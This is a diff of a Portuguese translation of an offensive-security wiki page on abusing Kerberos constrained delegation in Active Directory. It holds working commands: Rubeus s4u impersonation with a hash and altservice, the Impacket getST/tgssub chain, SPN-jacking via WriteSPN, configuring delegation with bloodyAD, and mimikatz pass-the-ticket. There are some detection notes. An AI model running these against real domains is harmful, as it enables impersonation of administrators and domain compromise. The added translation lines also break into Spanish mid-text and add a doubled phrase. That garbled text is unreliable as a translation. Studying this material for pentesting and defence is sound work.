@@ -1,21 +1,21 @@
-# Constrained Delegation
+# <span class="translation-source-anchor" id="constrained-delegation"></span>Delegação restrita
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Constrained Delegation
+## <span class="translation-source-anchor" id="constrained-delegation-1"></span>Delegação restrita
 
-Com isso, um administrador de domínio pode **permitir** que um computador **se passe por um usuário ou computador** perante qualquer **serviço** de uma máquina.
+Usando isso, um administrador de domínio pode **permitir** que um computador **se passe por um usuário ou computador** em qualquer **serviço** de uma máquina.
 
-- **Service for User to self (_S4U2self_):** Qualquer **conta de serviço que possua um SPN** geralmente pode obter um TGS para si mesma em nome de um usuário arbitrário. Se a conta também tiver [TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) (T2A4D) em _userAccountControl_, esse TGS será **forwardable**, o que torna a transição de protocolo diretamente útil para a **classic constrained delegation**.
-- **Service for User to Proxy(_S4U2proxy_):** Uma **conta de serviço** pode obter um TGS em nome de um usuário para os SPNs listados em **msDS-AllowedToDelegateTo**. O ticket de evidência usado em S4U2Proxy precisa ser um ticket **forwardable** para o serviço que está delegando: um ticket real de cliente para serviço capturado da vítima ou um gerado com **S4U2Self + T2A4D**.
+- **Serviço para Usuário para si mesmo (_S4U2self_):** Qualquer **conta de serviço que possua um SPN** geralmente pode obter um TGS para si mesma em nome de um usuário arbitrário. Se a conta também tiver [TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) (T2A4D) em _userAccountControl_, esse TGS será **encaminhável**, o que torna a transição de protocolo diretamente útil para a **delegação restrita clássica**.
+- **Serviço para Usuário via Proxy (_S4U2proxy_):** Uma **conta de serviço** pode obter um TGS em nome de um usuário para os SPNs listados em **msDS-AllowedToDelegateTo**. O tíquete de evidência usado no S4U2Proxy precisa ser um tíquete **encaminhável** para o serviço que delega: um tíquete real de cliente para serviço capturado da vítima ou um gerado com **S4U2Self + T2A4D**.
 
-**Nota**: Se um usuário estiver marcado no AD como ‘_Account is sensitive and cannot be delegated_’ ou for membro de **Protected Users**, geralmente **não será possível se passar por ele** por meio de constrained delegation. Em domínios modernos, prefira material **AES** em vez de presumir que apenas RC4 está disponível ao visar contas com delegação habilitada.
+**Observação**: se um usuário estiver marcado no AD como ‘_Conta confidencial e não pode ser delegada_’ ou for membro de **Protected Users**, geralmente **não será possível se passar por ele** por meio da delegação restrita. Em domínios modernos, prefira material **AES** em vez de pressupor que só há RC4 ao visar contas com delegação habilitada.
 
-Isso significa que, se você **comprometer o hash do serviço**, poderá **se passar por usuários** e obter **acesso** em nome deles a qualquer **serviço** nas máquinas indicadas (possível **privesc**).
+Isso significa que, se você **comprometer o hash do serviço** , poderá **se passar por usuários** e obter **acesso** , em nome deles, a qualquer **serviço** nas máquinas indicadas (possível **escalada de privilégios**).
 
-Além disso, você **não terá acesso apenas ao serviço que o usuário pode representar, mas também a qualquer serviço**, porque o SPN (o nome do serviço solicitado) não é verificado (essa parte do ticket não é criptografada/assinada). Portanto, se você tiver acesso ao **serviço CIFS**, também poderá acessar o **serviço HOST** usando, por exemplo, a flag `/altservice` do Rubeus. A mesma falha de troca de SPN é explorada pelo **Impacket getST -altservice** e por outras ferramentas.
+Além disso, você **não terá acesso apenas ao serviço pelo qual o usuário pode se passar, mas também a qualquer serviço** , porque o SPN (o nome do serviço solicitado) não é verificado (essa parte não é criptografada nem assinada no tíquete). Portanto, se você tiver acesso ao **serviço CIFS** , também poderá acessar o **serviço HOST** usando, por exemplo, a flag `/altservice` no Rubeus. A mesma vulnerabilidade de troca de SPN é explorada pelo **Impacket getST -altservice** e por outras ferramentas.
 
-Além disso, o **acesso ao serviço LDAP no DC** é o necessário para explorar um **DCSync**.
+Além disso, é necessário ter **acesso ao serviço LDAP no DC** para explorar um **DCSync**.
 
 ```bash:Enumerate
 # Powerview
@@ -35,33 +35,33 @@ bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap constra
 bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap s4u2proxy
 ```
 
-**Nota para o operador:** não confie apenas em capturas de tela do **ADUC** ou do BloodHound para revisar **gMSA/sMSA**. Essas contas geralmente ocultam a guia Delegação usual, então enumere diretamente os atributos brutos **`userAccountControl`** e **`msDS-AllowedToDelegateTo`**.
+**Nota para operadores:** não confie apenas no **ADUC** nem em capturas de tela do BloodHound para revisar **gMSA/sMSA** . Essas contas costumam ocultar a guia Delegação habitual; por isso, enumere diretamente os atributos **`userAccountControl`** e **`msDS-AllowedToDelegateTo`** brutos.
 
 ```bash:Quick Way
 # Generate TGT + TGS impersonating a user knowing the hash
 Rubeus.exe s4u /user:sqlservice /domain:testlab.local /rc4:2b576acbe6bcfda7294d6bd18041b8fe /impersonateuser:administrator /msdsspn:"CIFS/dcorp-mssql.dollarcorp.moneycorp.local" /altservice:ldap /ptt
 ```
 
-### Transição de protocolo vs. constrained delegation somente Kerberos
+### <span class="translation-source-anchor" id="protocol-transition-vs-kerberos-only-constrained-delegation"></span>Transição de protocolo versus delegação restrita somente com Kerberos
 
-Se a conta comprometida tiver **T2A4D**, geralmente você pode concluir a cadeia completa **`S4U2Self -> S4U2Proxy`** usando apenas a chave/TGT do serviço.<sup>[[2]](#references)</sup>
+Se a conta comprometida tiver **T2A4D**, geralmente você poderá completar toda a cadeia **`S4U2Self -> S4U2Proxy`** apenas com a chave/TGT do serviço.<sup>[[2]](#references)</sup>
 
-Se ela tiver apenas **`msDS-AllowedToDelegateTo`** (o modo clássico **"Use Kerberos only"**), ainda pode ser possível abusar da delegação, mas o ticket de evidência para S4U2Proxy precisa ser um **ticket encaminhável de usuário para serviço** para o serviço que está delegando. Uma opção é capturar um TGS da vítima de **LSASS/ccache** e usá-lo na segunda etapa (`/tgs:` no Rubeus). Um ticket S4U2Self **não encaminhável** não é suficiente para constrained delegation clássica; se esse for seu único ticket de evidência, confira [Resource-based Constrained Delegation](resource-based-constrained-delegation.md).<sup>[[2]](#references)</sup>
+Se ela tiver apenas **`msDS-AllowedToDelegateTo`** (o modo clássico **"Usar somente Kerberos"** ), ainda será possível abusar da delegação, mas o tíquete de evidência para S4U2Proxy precisará ser um **tíquete encaminhável de usuário para serviço** destinado ao serviço que delega. Uma opção é capturar um TGS da vítima em **LSASS/ccache** e fornecê-lo à segunda etapa (`/tgs:` no Rubeus). Um tíquete S4U2Self **não encaminhável** **não** é suficiente para a delegação restrita clássica; se esse for seu único tíquete de evidência, verifique a [Delegação Restrita Baseada em Recursos](resource-based-constrained-delegation.md).<sup>[[2]](#references)</sup>
 
-Outra opção condicional é usar um primeiro salto de [RBCD](resource-based-constrained-delegation.md) até o serviço que está delegando: se ele produzir um ticket **encaminhável** para o usuário e serviço pretendidos, esse ticket pode ser testado como evidência para um salto S4U2Proxy posterior no modo Kerberos-only. Confirme os flags do primeiro ticket, o SPN do serviço que está delegando, a allow-list do alvo e quaisquer restrições de delegação do usuário; controlar apenas um atributo RBCD não comprova o segundo salto.
+Outra opção condicional é fazer primeiro um salto [RBCD](resource-based-constrained-delegation.md) até o serviço que delega: se ele produzir um tíquete **encaminhável** para o usuário e o serviço pretendidos, esse tíquete poderá ser testado como evidência para um salto S4U2Proxy posterior somente com Kerberos. Confirme as flags do primeiro tíquete, o SPN do serviço que delega, a lista de permissões do destino e quaisquer restrições de delegação do usuário; controlar apenas um atributo RBCD não comprova que o segundo salto seja possível.
 
-### Observações sobre constrained delegation entre domínios (2025+)
+### <span class="translation-source-anchor" id="cross-domain-constrained-delegation-notes-2025"></span>Observações sobre delegação restrita entre domínios (2025+)
 
-Desde o **Windows Server 2012/2012 R2**, o KDC oferece suporte a **constrained delegation entre domínios/florestas** por meio de extensões S4U2Proxy. Builds modernos (Windows Server 2016–2025) mantêm esse comportamento e adicionam dois SIDs PAC para indicar a transição de protocolo:<sup>[[1]](#references)</sup>
+Desde **Windows Server 2012/2012 R2** , o KDC oferece suporte à **delegação restrita entre domínios/florestas** por meio das extensões S4U2Proxy. As versões modernas (Windows Server 2016–2025) mantêm esse comportamento e adicionam dois SIDs do PAC para sinalizar a transição de protocolo:<sup>[[1]](#references)</sup>
 
-- `S-1-18-1` (**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**) quando o usuário se autenticou normalmente.
-- `S-1-18-2` (**SERVICE_ASSERTED_IDENTITY**) quando um serviço afirmou a identidade por meio da transição de protocolo.
+- `S-1-18-1` (**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**) cuando el usuario se autenticó normalmente.
+- `S-1-18-2` (**SERVICE_ASSERTED_IDENTITY**) quando um serviço declarou a identidade por meio da transição de protocolo.
 
-Quando a transição de protocolo é usada entre domínios, espere encontrar `SERVICE_ASSERTED_IDENTITY` dentro do PAC, confirmando que a etapa S4U2Proxy foi bem-sucedida.<sup>[[1]](#references)</sup>
+Espere encontrar `SERVICE_ASSERTED_IDENTITY` dentro do PAC quando a transição de protocolo é usada entre domínios, confirmando que a etapa S4U2Proxy foi bem-sucedida.<sup>[[1]](#references)</sup>
 
-### Ferramentas Impacket / Linux (altservice e S4U completo)
+### <span class="translation-source-anchor" id="impacket--linux-tooling-altservice--full-s4u"></span>Herramientas de Impacket / Linux (altservice y S4U completo)
 
-Versões recentes do Impacket (0.11.x+) expõem a mesma cadeia S4U e a troca de SPN que o Rubeus:<sup>[[2]](#references)</sup>
+As versões recentes do Impacket (0.11.x+) expõem a mesma cadeia S4U e a troca de SPN que o Rubeus:<sup>[[2]](#references)</sup>
 
 ```bash
 # Get TGT for delegating service (hash/aes)
@@ -82,18 +82,18 @@ tgssub.py -in Administrator.ccache -out Administrator_HOST.ccache -altservice ho
 export KRB5CCNAME=Administrator_HOST.ccache
 ```
 
-Se preferir forjar primeiro o ST do usuário (por exemplo, usando apenas o hash offline), combine **ticketer.py** com **getST.py** para S4U2Proxy. **tgssub.py** também é útil quando você já tem um ccache funcional e só precisa trocar a classe de serviço pelo mesmo host. Consulte o issue #1713 do Impacket para conhecer os problemas atuais (KRB_AP_ERR_MODIFIED quando o ST forjado não corresponde à chave do SPN).<sup>[[2]](#references)</sup>
+Se preferir forjar primeiro o ST do usuário (por exemplo, se só tiver um hash offline), combine **ticketer.py** com **getST.py** para S4U2Proxy. `tgssub.py` também é útil quando você já tem um ccache funcional e só precisa trocar a classe de serviço para o mesmo host. Consulte o issue #1713 aberto do Impacket para conhecer as peculiaridades atuais (KRB_AP_ERR_MODIFIED quando o ST forjado não corresponde à chave do SPN).<sup>[[2]](#references)</sup>
 
-### SPN-jacking: redirecionando um alvo de delegação restrita
+### <span class="translation-source-anchor" id="spn-jacking-redirecting-a-constrained-delegation-target"></span>SPN-jacking: redirigir un destino de delegación restringida
 
-A delegação restrita clássica autoriza uma **string SPN** em `msDS-AllowedToDelegateTo`, não um SID de destino imutável. Durante o S4U2Proxy, o KDC resolve a conta que possui atualmente esse SPN e criptografa o ticket de serviço com a chave de longo prazo dessa conta. Portanto, controlar a conta delegante e ter `WriteSPN` sobre outra conta de serviço/computador permite redirecionar uma restrição de delegação inalterada sem `SeEnableDelegationPrivilege`.<sup>[[5]](#references)[[6]](#references)</sup>
+La delegación restringida clásica autoriza una **cadena SPN** en `msDS-AllowedToDelegateTo`, no un SID de destino inmutable. Durante o S4U2Proxy, o KDC resolve a conta que atualmente possui esse SPN e criptografa o tíquete de serviço com a chave de longo prazo dessa conta. Portanto, o controle da conta que delega, juntamente com `WriteSPN` em outra conta de serviço/computador, pode redirecionar uma restrição de delegação inalterada sem `SeEnableDelegationPrivilege`.<sup>[[5]](#references)[[6]](#references)</sup>
 
-Existem duas variantes:<sup>[[5]](#references)</sup>
+Hay dos variantes:<sup>[[5]](#references)</sup>
 
-- **Ghost SPN-jacking:** o SPN permitido está órfão porque seu antigo proprietário foi excluído, renomeado ou teve o SPN removido. Adicione-o diretamente à conta de destino desejada.
-- **Live SPN-jacking:** o SPN ainda pertence a uma conta de origem. A validação de SPN duplicado normalmente bloqueia a gravação no destino, então é necessário ter `WriteSPN` em ambos os objetos: remova-o da origem, adicione-o ao destino, obtenha o ticket e restaure o registro original.
+- **Sequestro de SPN fantasma:** o SPN permitido está órfão porque seu antigo proprietário foi excluído, renomeado ou teve o SPN removido. Adicione-o diretamente à conta de destino desejada.
+- **SPN-jacking ativo:** o SPN ainda pertence a uma conta de origem. A validação de SPNs duplicados normalmente impede a gravação no destino, por isso é necessário ter `WriteSPN` em ambos os objetos: remova-o da origem, adicione-o ao destino, obtenha o ticket e restaure o registro original.
 
-O fluxo Linux abstrato a seguir move um SPN permitido, executa S4U como a principal delegante comprometida e reescreve o nome de serviço do ticket para um serviço útil no novo destino.<sup>[[5]](#references)[[6]](#references)</sup>
+O fluxo abstrato do Linux a seguir move um SPN permitido, executa S4U como a entidade delegadora comprometida e reescreve o nome do serviço do tíquete para corresponder a um serviço útil no novo destino.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 # Omit this deletion for a ghost SPN
@@ -108,13 +108,13 @@ getST.py -dc-ip "$DC_IP" -spn "$DELEGATED_SPN" \
   "$DOMAIN/$DELEGATING_ACCOUNT:$DELEGATING_PASSWORD"
 ```
 
-`-altservice` é a segunda primitiva, separada. O ticket S4U2Proxy foi criptografado para a conta que agora possui `$DELEGATED_SPN`; como o nome do serviço do ticket (`sname`) fica fora do corpo criptografado do ticket, as ferramentas podem substituir outra classe de serviço/nome de host cujo serviço use a mesma chave de conta. O SPN-jacking primeiro altera **qual chave de conta** protege o ticket, enquanto a substituição da classe de serviço altera **onde esse ticket é apresentado**.<sup>[[5]](#references)[[6]](#references)</sup>
+`-altservice` é a segunda primitiva, independente. O ticket S4U2Proxy foi criptografado para a conta que agora possui `$DELEGATED_SPN`; como o nome do serviço do ticket (`sname`) fica fora do corpo criptografado do ticket, as ferramentas podem substituir por outra classe de serviço/nome de host cujo serviço use essa mesma chave de conta. O SPN-jacking altera primeiro **qual chave de conta** protege o ticket, enquanto a substituição da classe de serviço altera **onde esse ticket é apresentado**.<sup>[[5]](#references)[[6]](#references)</sup>
 
-Para fazer live jacking, reverta as duas gravações LDAP imediatamente após obter o ticket, para evitar interromper o serviço legítimo. Em DCs com auditoria de contas de computador ativada, procure o evento de Segurança **4742**, no qual `servicePrincipalName` é removido de um computador e adicionado a outro pouco depois, especialmente quando o hostname do SPN difere do `dNSHostName` do destino. Correlacione com o evento **4769**: S4U2Self apresenta a mesma conta como cliente/serviço, enquanto S4U2Proxy preenche **Transited Services**.<sup>[[5]](#references)</sup>
+No jacking em tempo real, reverta as duas gravações LDAP imediatamente após obter o ticket para evitar interromper o serviço legítimo. Em controladores de domínio com auditoria de contas de computador habilitada, procure o evento de Segurança **4742** quando `servicePrincipalName` for removido de um computador e adicionado pouco depois a outro, especialmente quando o nome de host do SPN for diferente de `dNSHostName` do destino. Correlacione com o evento **4769**: S4U2Self apresenta a mesma conta como cliente/serviço, enquanto S4U2Proxy preenche **Serviços transitados**.<sup>[[5]](#references)</sup>
 
-### Configurando a delegação em uma conta controlada
+### <span class="translation-source-anchor" id="configuring-delegation-on-a-controlled-account"></span>Configurar la delegación en una cuenta controlada
 
-Esse caminho exige **acesso efetivo de gravação** aos atributos de delegação da conta de computador ou serviço (por exemplo, `GenericAll` ou `WriteDACL` seguido de uma alteração na ACL) **e** o direito de usuário `SeEnableDelegationPrivilege` para a conta que faz a alteração LDAP. A Microsoft exige esse privilégio quando `msDS-AllowedToDelegateTo` é modificado; direitos de controle do objeto, por si só, não o contornam. Verifique ambos os pré-requisitos antes de usar um cliente LDAP como **bloodyAD** para configurar a delegação com transição de protocolo.<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
+Este caminho requer **acesso efetivo de gravação** aos atributos de delegação da conta do computador ou do serviço (por exemplo, `GenericAll` ou `WriteDACL` seguido de uma alteração na ACL) **e** o direito de usuário `SeEnableDelegationPrivilege` para a conta que realiza a alteração LDAP. A Microsoft exige esse privilégio quando `msDS-AllowedToDelegateTo` é modificado; os direitos de controle do objeto, por si só, não o contornam. Verifique os dois pré-requisitos antes de usar um cliente LDAP, como o **bloodyAD** , para configurar a delegação de delegação com transição de protocolo.<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
 
 ```bash
 # Set TRUSTED_TO_AUTH_FOR_DELEGATION and point delegation to CIFS/DC
@@ -122,9 +122,9 @@ KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local add uac W
 KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local set object WEBSRV$ msDS-AllowedToDelegateTo -v 'cifs/dc.corp.local'
 ```
 
-Uma conta de computador existente pode ser candidata mesmo quando `ms-DS-MachineAccountQuota` é zero; essa quota limita a rota padrão de criação de novos computadores, não os direitos sobre um objeto existente. Para usar a delegação configurada, você também precisa controlar a chave ou a senha da conta delegante, ter um nome principal de serviço válido e um usuário-alvo cujas credenciais possam ser delegadas. Essas condições e o acesso efetivo ao diretório devem ser verificados separadamente.
+Uma conta de computador existente pode ser uma candidata mesmo quando `ms-DS-MachineAccountQuota` é zero; essa quota limita a rota padrão de criação de novos computadores, não os direitos sobre um objeto existente. Para usar a delegação configurada, você também precisa controlar a chave ou a senha da conta delegante, ter um nome principal de serviço válido e um usuário-alvo cujas credenciais possam ser delegadas. Essas condições e o acesso efetivo ao diretório devem ser verificados separadamente.
 
-- Step 1: **Obter o TGT do serviço permitido**
+- Etapa 1: **Obter o TGT do serviço permitido**
 
 ```bash:Get TGT
 # The first step is to get a TGT of the service that can impersonate others
@@ -146,11 +146,11 @@ tgt::ask /user:dcorp-adminsrv$ /domain:sub.domain.local /rc4:8c6264140d5ae7d03f7
 ```
 
 > [!WARNING]
-> Existem **outras maneiras de obter um ticket TGT** ou o **RC4** ou **AES256** sem ser SYSTEM no computador, como Printer Bug e unconstrained delegation, NTLM relaying e abuso do Active Directory Certificate Service
+> Há **outras maneiras de obter um ticket TGT** ou o **RC4** ou **AES256** sem ser SYSTEM no computador, como o Printer Bug e a delegação irrestrita, o retransmissor NTLM e o abuso dos Serviços de Certificados do Active Directory
 >
-> **Apenas tendo esse ticket TGT (ou hash), você pode realizar esse ataque sem comprometer o computador inteiro.**
+> **Basta ter esse ticket TGT (ou o hash) para realizar este ataque sem comprometer o computador inteiro.**
 
-- Step2: **Obter o TGS para o serviço, personificando o usuário**
+- Etapa 2: **Obter um TGS para o serviço, personificando o usuário**
 
 ```bash:Using Rubeus
 # Obtain a TGS of the Administrator user to self
@@ -184,11 +184,11 @@ Invoke-Mimikatz -Command '"kerberos::ptt TGS_Administrator@dollarcorp.moneycorp.
 
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
-- [1] [Visão geral da Delegação Restrita do Kerberos (Microsoft Learn, 2025)](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
-- [2] [Abusando da Delegação com Impacket (Parte 2): Delegação Restrita (Black Hills, 2025)](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
-- [3] [Delegação Restrita do Kerberos (ired.team)](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
-- [4] [Kerberosity Killed the Domain: Uma visão geral ofensiva do Kerberos (SpecterOps)](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
-- [5] [Elad Shamir - SPN-jacking: um caso extremo de abuso de WriteSPN](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
-- [6] [0xdf - HTB Pirate](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
+- [1] [Visão geral da delegação restrita do Kerberos (Microsoft Learn, 2025)](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
+- [2] [Abusando da delegação com Impacket (Parte 2): delegação restrita (Black Hills, 2025)](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
+- [3] [Delegação restrita do Kerberos (ired.team)](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
+- [4] [Kerberosity Killed the Domain: uma visão geral ofensiva do Kerberos (SpecterOps)](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
+- [5] [Elad Shamir - SPN-jacking: um caso extremo de abuso do WriteSPN](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
+- [6] [0xdf - HTB Pirata](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
 
 {{#include ../../banners/hacktricks-training.md}}
